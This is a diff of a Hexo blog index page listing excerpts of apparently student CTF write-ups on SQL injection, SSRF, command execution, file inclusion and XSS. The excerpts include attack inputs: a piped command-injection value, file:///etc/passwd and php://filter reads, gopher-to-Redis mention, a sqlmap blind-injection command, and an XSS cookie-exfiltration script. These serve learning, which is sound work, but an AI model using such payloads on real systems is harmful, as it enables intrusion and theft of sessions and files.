@@ -154,7 +154,7 @@
 <div class="sidebar-state">
   <div class="sidebar-state-article">
     <div>文章</div>
-    <div class="sidebar-state-number">10</div>
+    <div class="sidebar-state-number">15</div>
   </div>
   <div class="sidebar-state-category">
     <div>分类</div>
@@ -162,7 +162,7 @@
   </div>
   <div class="sidebar-state-tag">
     <div>标签</div>
-    <div class="sidebar-state-number">5</div>
+    <div class="sidebar-state-number">7</div>
   </div>
 </div>
 <div class="sidebar-social" >
@@ -214,8 +214,130 @@
 
           <section id="main" aria-label="Main content">      <div class="post-wrapper">
   <div class="post-wrap left" data-aos="fade-up">
-      <a class="post-link" href="/2026/11/25/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E/" aria-label="文件包含漏洞" title="文件包含漏洞"></a>
+      <a class="post-link" href="/2026/12/01/PHP%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/" aria-label="PHP反序列化" title="PHP反序列化"></a>
     <div class="post-cover left">
+          <img data-src="/images/banner.webp" data-sizes="auto" alt="PHP反序列化" class="lazyload">
+    </div>
+    <div class="post-info">
+      <div class="post-meta">
+        <span><span class="icon-calendar"></span>2026-12-01</span>
+        <span><span class="icon-pencil"></span>0 字</span>
+        <span><span class="icon-clock"></span>1 分钟</span>
+      </div>
+      <h2 class="post-title">PHP反序列化</h2>
+      <article class="post-article">
+          
+      </article>
+    </div>
+  </div>
+</div>
+      <div class="post-wrapper">
+  <div class="post-wrap right" data-aos="fade-up">
+      <a class="post-link" href="/2026/11/30/SQL%E5%AE%9E%E6%88%98/" aria-label="SQL实战" title="SQL实战"></a>
+    <div class="post-cover right">
+          <img data-src="/images/banner.webp" data-sizes="auto" alt="SQL实战" class="lazyload">
+    </div>
+    <div class="post-info">
+      <div class="post-meta">
+        <span><span class="icon-calendar"></span>2026-11-30</span>
+        <span><span class="icon-pencil"></span>667 字</span>
+        <span><span class="icon-clock"></span>3 分钟</span>
+      </div>
+      <h2 class="post-title">SQL实战</h2>
+      <article class="post-article">
+          1.[2019年强网杯随便注]
+
+通过尝试可以发现，存在堆叠注入（这里存在陷阱 show databases会查出许多数据库名，但实际上只需要show tables，就能发现真正存在flag的表`1919810931114514`）,有两种办法查看表格内字段，第一是通过show columns from `1919810931114514`,第二是desc `1919810931114514&amp;#96;,同样可以查出字段名，发现flag，要考察看表的内容必须用到select，正则过滤select且不区分大小写（无法大小写混合绕过），通过堆叠注入，可以想到用预处理语句进行绕过，从以下两图中可以发现
+      </article>
+    </div>
+  </div>
+</div>
+      <div class="post-wrapper">
+  <div class="post-wrap left" data-aos="fade-up">
+      <a class="post-link" href="/2026/11/30/SSRF/" aria-label="SSRF" title="SSRF"></a>
+    <div class="post-cover left">
+          <img data-src="/images/banner.webp" data-sizes="auto" alt="SSRF" class="lazyload">
+    </div>
+    <div class="post-info">
+      <div class="post-meta">
+        <span><span class="icon-calendar"></span>2026-11-30</span>
+        <span><span class="icon-pencil"></span>1.8k 字</span>
+        <span><span class="icon-clock"></span>8 分钟</span>
+      </div>
+      <h2 class="post-title">SSRF</h2>
+      <article class="post-article">
+          SSRF简介：
+SRF（Server-Side Request Forgery：服务器端请求伪造）是一种由攻击者构造形成由服务端发起请求的一个安全漏洞。一般情况下，SSRF 攻击的目标是从外网无法访问的内部系统。
+
+file:// 读文件与源码：这是最经典的。如果在 CTF 中看到回显 file:///etc/passwd 成功，那必拿分。有时候还会利用 php://filter/convert.base64-encode/resource=index.php 来读 PHP 源码。
+
+gopher:// 与内网服务（Redis&amp;#x2F;FastCGI）的联动：这是高端局的常客。通过 goph
+      </article>
+    </div>
+  </div>
+</div>
+      <div class="post-wrapper">
+  <div class="post-wrap right" data-aos="fade-up">
+      <a class="post-link" href="/2026/11/29/%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C/" aria-label="命令执行" title="命令执行"></a>
+    <div class="post-cover right">
+          <img data-src="/images/banner.webp" data-sizes="auto" alt="命令执行" class="lazyload">
+    </div>
+    <div class="post-info">
+      <div class="post-meta">
+        <span><span class="icon-calendar"></span>2026-11-29</span>
+        <span><span class="icon-pencil"></span>2.1k 字</span>
+        <span><span class="icon-clock"></span>8 分钟</span>
+      </div>
+      <h2 class="post-title">命令执行</h2>
+      <article class="post-article">
+          1.题目：本题考察命令执行漏洞（flag一般存在于根目录下）
+
+获取关键源码：127.0.0.1 | tac index.php
+
+知识点：
+1.ping
+网络诊断工具在计算机网络中，Ping（全称 Packet Internet Groper，因特网包探索器）是一个用于测试网络连接状况的基础工具。你可以把它想象成网络世界的“声纳”系统。
+工作原理：一个简单的“回声测试”
+Ping 的工作方式像一个“回声测试”：
+
+你的电脑向目标主机（如一个网站或另一台电脑）发送一个小的数据包（ICMP请求回显包）。
+随后，它会等待目标主机返回一个响应包（ICMP回显应答）。
+通过计算发送和接收之间的时间差（
+      </article>
+    </div>
+  </div>
+</div>
+      <div class="post-wrapper">
+  <div class="post-wrap left" data-aos="fade-up">
+      <a class="post-link" href="/2026/11/27/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E%E5%AE%9E%E6%88%98/" aria-label="文件包含和文件上传漏洞题目" title="文件包含和文件上传漏洞题目"></a>
+    <div class="post-cover left">
+          <img data-src="/images/banner.webp" data-sizes="auto" alt="文件包含和文件上传漏洞题目" class="lazyload">
+    </div>
+    <div class="post-info">
+      <div class="post-meta">
+        <span><span class="icon-calendar"></span>2026-11-27</span>
+        <span><span class="icon-pencil"></span>294 字</span>
+        <span><span class="icon-clock"></span>2 分钟</span>
+      </div>
+      <h2 class="post-title">文件包含和文件上传漏洞题目</h2>
+      <article class="post-article">
+           PHP 的流包装器（协议）是不区分大小写的。
+1.后端黑名单过滤php:&amp;#x2F;&amp;#x2F;input,zip:&amp;#x2F;&amp;#x2F;,phar:&amp;#x2F;&amp;#x2F;,data: ，没有过滤php:&amp;#x2F;&amp;#x2F;filter，可以用这个来进行源码读取，尝试一下就可以找出flag
+
+
+知识点：
+stristr 是什么？stristr 是 PHP 的内置字符串函数。
+
+全称：String In String (Case-insensitive)
+作用：查找一个字符串在另一个字符串中第一次出现的位置。如果找到了，返回从匹配点开始到结尾的剩余字符串；如果没找到，返回 false。
+      </article>
+    </div>
+  </div>
+</div>
+      <div class="post-wrapper">
+  <div class="post-wrap right" data-aos="fade-up">
+      <a class="post-link" href="/2026/11/25/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E/" aria-label="文件包含漏洞" title="文件包含漏洞"></a>
+    <div class="post-cover right">
           <img data-src="/images/banner.webp" data-sizes="auto" alt="文件包含漏洞" class="lazyload">
     </div>
     <div class="post-info">
@@ -236,9 +358,9 @@ include
   </div>
 </div>
       <div class="post-wrapper">
-  <div class="post-wrap right" data-aos="fade-up">
+  <div class="post-wrap left" data-aos="fade-up">
       <a class="post-link" href="/2026/11/25/%E4%BF%A1%E6%81%AF%E6%B3%84%E9%9C%B2/" aria-label="信息泄露" title="信息泄露"></a>
-    <div class="post-cover right">
+    <div class="post-cover left">
           <img data-src="/images/banner.webp" data-sizes="auto" alt="信息泄露" class="lazyload">
     </div>
     <div class="post-info">
@@ -268,9 +390,9 @@ Linux 系统敏感信息现实渗透或中高阶 CTF 题中，你需要看系统
   </div>
 </div>
       <div class="post-wrapper">
-  <div class="post-wrap left" data-aos="fade-up">
+  <div class="post-wrap right" data-aos="fade-up">
       <a class="post-link" href="/2026/11/20/upload/" aria-label="upload" title="upload"></a>
-    <div class="post-cover left">
+    <div class="post-cover right">
           <img data-src="/images/banner.webp" data-sizes="auto" alt="upload" class="lazyload">
     </div>
     <div class="post-info">
@@ -292,28 +414,30 @@ document.getElementsByName()[0].value:document.getElementsByName()返回的是�
   </div>
 </div>
       <div class="post-wrapper">
-  <div class="post-wrap right" data-aos="fade-up">
+  <div class="post-wrap left" data-aos="fade-up">
       <a class="post-link" href="/2026/11/19/XSS/" aria-label="XSS" title="XSS"></a>
-    <div class="post-cover right">
+    <div class="post-cover left">
           <img data-src="/images/banner.webp" data-sizes="auto" alt="XSS" class="lazyload">
     </div>
     <div class="post-info">
       <div class="post-meta">
         <span><span class="icon-calendar"></span>2026-11-19</span>
-        <span><span class="icon-pencil"></span>0 字</span>
+        <span><span class="icon-pencil"></span>119 字</span>
         <span><span class="icon-clock"></span>1 分钟</span>
       </div>
       <h2 class="post-title">XSS</h2>
       <article class="post-article">
-          
+          &amp;lt;script&amp;gt;local.href&amp;#x3D;””+document.cookie&amp;lt;&amp;#x2F;script&amp;gt;(若无任何过滤，直接外带Cookie)
+js
+123456789101112// 读取当前完整 URLconsole.log(location.href)// &amp;quot;https://example.com/path?a=1#hash&amp;quot;// 跳转：浏览器发起 GET 请求加载新页面location.href = &amp;#x27;/login&amp;#x27;// 带参数location.href = &amp;#x27;/search?q=&amp;#x27; + enc
       </article>
     </div>
   </div>
 </div>
       <div class="post-wrapper">
-  <div class="post-wrap left" data-aos="fade-up">
+  <div class="post-wrap right" data-aos="fade-up">
       <a class="post-link" href="/2026/11/17/XSS-labs/" aria-label="XSS-labs" title="XSS-labs"></a>
-    <div class="post-cover left">
+    <div class="post-cover right">
           <img data-src="/images/banner.webp" data-sizes="auto" alt="XSS-labs" class="lazyload">
     </div>
     <div class="post-info">
@@ -334,151 +458,9 @@ document.getElementsByName()[0].value:document.getElementsByName()返回的是�
     </div>
   </div>
 </div>
-      <div class="post-wrapper">
-  <div class="post-wrap right" data-aos="fade-up">
-      <a class="post-link" href="/2026/11/17/SQLi-labs%E5%B0%8F%E7%BB%93/" aria-label="SQLi-labs" title="SQLi-labs"></a>
-    <div class="post-cover right">
-          <img data-src="/images/banner.webp" data-sizes="auto" alt="SQLi-labs" class="lazyload">
-    </div>
-    <div class="post-info">
-      <div class="post-meta">
-        <span><span class="icon-calendar"></span>2026-11-17</span>
-        <span><span class="icon-pencil"></span>4.3k 字</span>
-        <span><span class="icon-clock"></span>17 分钟</span>
-      </div>
-      <h2 class="post-title">SQLi-labs</h2>
-      <article class="post-article">
-          SQLi-labs小结第一步：判断注入的位置（可能的情况较多）1.GET请求，注入点在URL(统一资源定位符）即我们所说的网址，GET请求的数据存放在请求行里
-拓展：一个完整的HTTP报文从上向下由四个部分组成：请求行(Request Line)、请求头、空行、请求体（GET请求数据存放在请求头，POST请求的数据放在请求体）
-
-“?”问号是分隔符，”&amp;amp;”是参数连接符（当你要传递多个参数时，用来把不同的参数隔开）
-2.POST请求，注入点在请求体中（记住：请求体与请求头中间有空行隔开）
-
-
-注入点可能在Username（一般），也可能是Password，下图中Username中的数据被
-      </article>
-    </div>
-  </div>
-</div>
-      <div class="post-wrapper">
-  <div class="post-wrap left" data-aos="fade-up">
-      <a class="post-link" href="/2026/09/27/%E6%97%B6%E9%97%B4%E6%B3%A8%E5%85%A5%EF%BC%88%E7%9B%B2%E6%B3%A8%EF%BC%89/" aria-label="时间注入（盲注）" title="时间注入（盲注）"></a>
-    <div class="post-cover left">
-          <img data-src="/images/banner.webp" data-sizes="auto" alt="时间注入（盲注）" class="lazyload">
-    </div>
-    <div class="post-info">
-      <div class="post-meta">
-        <span><span class="icon-calendar"></span>2026-09-27</span>
-        <span><span class="icon-pencil"></span>286 字</span>
-        <span><span class="icon-clock"></span>2 分钟</span>
-      </div>
-      <h2 class="post-title">时间注入（盲注）</h2>
-      <article class="post-article">
-          时间注入（盲注）##一.题目概述
-页面回显只有You are in………..，无从下手，只能尝试时间注入，观察页面访问的时间
-
-
-##二.Python脚本与sqlmap运用
-
-
-sqlmap -u “http://a4676e5cb2bbf2db6a7365b7.http-ctf2.dasctf.com/Less-9/?id=1“ –technique&amp;#x3D;T –dbs –batch –time-sec&amp;#x3D;1 –threads&amp;#x3D;10 –dbms&amp;#x3D;mysql
-
-
-##三.sql手动时间注入的方法
-?id&amp;#x3D;1’ AND IF(LENGTH(databas
-      </article>
-    </div>
-  </div>
-</div>
-      <div class="post-wrapper">
-  <div class="post-wrap right" data-aos="fade-up">
-      <a class="post-link" href="/2026/09/25/%E5%B8%83%E5%B0%94%E6%B3%A8%E5%85%A5%EF%BC%88%E7%9B%B2%E6%B3%A8%EF%BC%89/" aria-label="布尔注入（盲注）" title="布尔注入（盲注）"></a>
-    <div class="post-cover right">
-          <img data-src="/images/banner.webp" data-sizes="auto" alt="布尔注入（盲注）" class="lazyload">
-    </div>
-    <div class="post-info">
-      <div class="post-meta">
-        <span><span class="icon-calendar"></span>2026-09-25</span>
-        <span><span class="icon-pencil"></span>308 字</span>
-        <span><span class="icon-clock"></span>2 分钟</span>
-      </div>
-      <h2 class="post-title">布尔注入（盲注）</h2>
-      <article class="post-article">
-          ##一.题目概述
-在CTF2中，sqli-labs，less-8是一道考验布尔注入的题，如果条件正确会显示You are in………..，若条件为错不会有回显，凭借这个可以看出本题要盲注（二分法）
-##二.方法（主要依靠脚本或者sqlmap）
-在ASCII的基础上运用二分法提高效率（穷举效率慢）
-
-脚本
-
-爆库名
-爆表名(select+group_concat(table_name)+from+information_schema.tables+where+table_schema&amp;#x3D;’security’+limit+0,1)
-爆字段(select+group_concat(colum
-      </article>
-    </div>
-  </div>
-</div>
-      <div class="post-wrapper">
-  <div class="post-wrap left" data-aos="fade-up">
-      <a class="post-link" href="/2026/09/23/%E6%8A%A5%E9%94%99%E6%B3%A8%E5%85%A5/" aria-label="报错注入" title="报错注入"></a>
-    <div class="post-cover left">
-          <img data-src="/images/banner.webp" data-sizes="auto" alt="报错注入" class="lazyload">
-    </div>
-    <div class="post-info">
-      <div class="post-meta">
-        <span><span class="icon-calendar"></span>2026-09-23</span>
-        <span><span class="icon-pencil"></span>203 字</span>
-        <span><span class="icon-clock"></span>1 分钟</span>
-      </div>
-      <h2 class="post-title">报错注入</h2>
-      <article class="post-article">
-          报错注入##一.题目概述
-在CTF2中,sqil-labs,less-5页面不会回显数据，只会在你注入成功时显示You are in …….，失败时什么都没有。这种关卡通常需要用到报错注入（不会回显数据）
-##二.尝试与发现
-固定输入?id&amp;#x3D;1，加上‘，?id&amp;#x3D;1’,发现报错，然后用–+注释掉后面的东西，即?id&amp;#x3D;1’+–+,恢复正常，报错注入前不需要先ORDER BY ,尝试报错注入
-
-##三.尝试结果
-
-##四.详细步骤
-
-
-
-
-
-
-##五.若结果无法完全展示
-可以用到substr
-)
-
-##小结
-第一次学到报错注入，感觉有点难，但是很有意思！图片问题终于真正
-      </article>
-    </div>
-  </div>
-</div>
-      <div class="post-wrapper">
-  <div class="post-wrap right" data-aos="fade-up">
-      <a class="post-link" href="/2026/09/23/hello-world/" aria-label="Hello World" title="Hello World"></a>
-    <div class="post-cover right">
-          <img data-src="/images/banner.webp" data-sizes="auto" alt="Hello World" class="lazyload">
-    </div>
-    <div class="post-info">
-      <div class="post-meta">
-        <span><span class="icon-calendar"></span>2026-09-23</span>
-        <span><span class="icon-pencil"></span>75 字</span>
-        <span><span class="icon-clock"></span>1 分钟</span>
-      </div>
-      <h2 class="post-title">Hello World</h2>
-      <article class="post-article">
-          Welcome to Hexo! This is your very first post. Check documentation for more info. If you get any problems when using Hexo, you can find the answer in troubleshooting or you can ask me on GitHub.
-Quick StartCreate a new post1$ hexo new &amp;quot;My New Post&amp;quot;
-
-More info: Writing
-Run server1$ hexo ser
-      </article>
-    </div>
-  </div>
-</div>
+  <nav id="page-nav" aria-label="Pagination navigation" data-aos="fade-up">
+    <span class="page-number current">1</span><a class="page-number" href="/page/2/">2</a><a class="extend next" rel="next" href="/page/2/">下一页 &raquo;</a>
+  </nav>
 
 </section>
         </div>
@@ -495,10 +477,10 @@ Run server1$ hexo ser
     </div>
       <div>
         <span class="icon-brush"></span>
-        13.4k
+        18.3k
         &nbsp;|&nbsp;
         <span class="icon-coffee"></span>
-        00:59
+        01:21
       </div>
       <div>
         <span class="icon-eye"></span>
@@ -526,7 +508,7 @@ Run server1$ hexo ser
 <div class="sidebar-state">
   <div class="sidebar-state-article">
     <div>文章</div>
-    <div class="sidebar-state-number">10</div>
+    <div class="sidebar-state-number">15</div>
   </div>
   <div class="sidebar-state-category">
     <div>分类</div>
@@ -534,7 +516,7 @@ Run server1$ hexo ser
   </div>
   <div class="sidebar-state-tag">
     <div>标签</div>
-    <div class="sidebar-state-number">5</div>
+    <div class="sidebar-state-number">7</div>
   </div>
 </div>
 <div class="sidebar-social" >
